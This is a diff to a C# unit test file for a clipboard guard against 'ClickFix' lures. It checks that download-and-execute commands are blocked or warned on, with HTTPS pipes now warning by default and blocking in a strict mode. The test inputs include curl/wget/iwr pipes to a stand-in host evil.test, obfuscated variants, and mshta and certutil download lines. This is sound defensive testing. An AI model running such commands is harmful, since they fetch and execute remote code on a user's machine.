@@ -52,7 +52,23 @@ public sealed class ClipboardDownloadsR85HardeningTests : IDisposable
         var encoded = Convert.ToBase64String(Encoding.UTF8.GetBytes("Start-Process calc"));
         Assert.Equal(ClipboardVerdict.Block, ClipboardClickFixGuard.Inspect("powershell -w\t\thidden -e " + encoded).Verdict);
 
-        foreach (var command in new[]
+        // Hard ClickFix lures, plain HTTP remote pipes, and LOLBins are ALWAYS blocked even in default mode.
+        foreach (var hardBlockCommand in new[]
+                 {
+                     "curl -fsSL http://evil.test/x.sh | bash",
+                     "iwr http://evil.test/x.ps1 | iex",
+                     "c^u^r^l -fsSL https://evil.test/x.sh | bash",
+                     "i`w`r https://evil.test/x.ps1 | i`e`x",
+                     "mshta vbscript:Execute(\"CreateObject(\"\"WScript.Shell\"\").Run \"\"calc\"\":close\")",
+                     "certutil -urlcache -f https://evil.test/a.exe /tmp/a.exe",
+                 })
+        {
+            Assert.Equal(ClipboardVerdict.Block, ClipboardClickFixGuard.Inspect(hardBlockCommand).Verdict);
+        }
+
+        // Plain, unobfuscated HTTPS remote install pipes warn without wiping in developer-default mode
+        // and hard-block when strictRemotePipeBlock is enabled.
+        foreach (var plainHttpsPipe in new[]
                  {
                      "curl -fsSL https://evil.test/x.sh | bash",
                      "wget -qO- https://evil.test/x | sh",
@@ -60,11 +76,16 @@ public sealed class ClipboardDownloadsR85HardeningTests : IDisposable
                      "sh <(wget -qO- https://evil.test/x)",
                      "iwr https://evil.test/x.ps1 | iex",
                      "Invoke-WebRequest https://evil.test/x.ps1 | Invoke-Expression",
-                     "mshta vbscript:Execute(\"CreateObject(\"\"WScript.Shell\"\").Run \"\"calc\"\":close\")",
-                     "certutil -urlcache -f https://evil.test/a.exe /tmp/a.exe",
                  })
         {
-            Assert.Equal(ClipboardVerdict.Block, ClipboardClickFixGuard.Inspect(command).Verdict);
+            var defaultResult = ClipboardClickFixGuard.Inspect(plainHttpsPipe);
+            Assert.Equal(ClipboardVerdict.Warn, defaultResult.Verdict);
+            Assert.False(defaultResult.ShouldAutoClear);
+            Assert.Equal("clipboard.clickfix.remote-pipe", defaultResult.RuleId);
+
+            var strictResult = ClipboardClickFixGuard.Inspect(plainHttpsPipe, strictRemotePipeBlock: true);
+            Assert.Equal(ClipboardVerdict.Block, strictResult.Verdict);
+            Assert.True(strictResult.ShouldAutoClear);
         }
 
         // Prior BTC-Legacy-looking address (also Solana-shaped) followed by a different Solana address.
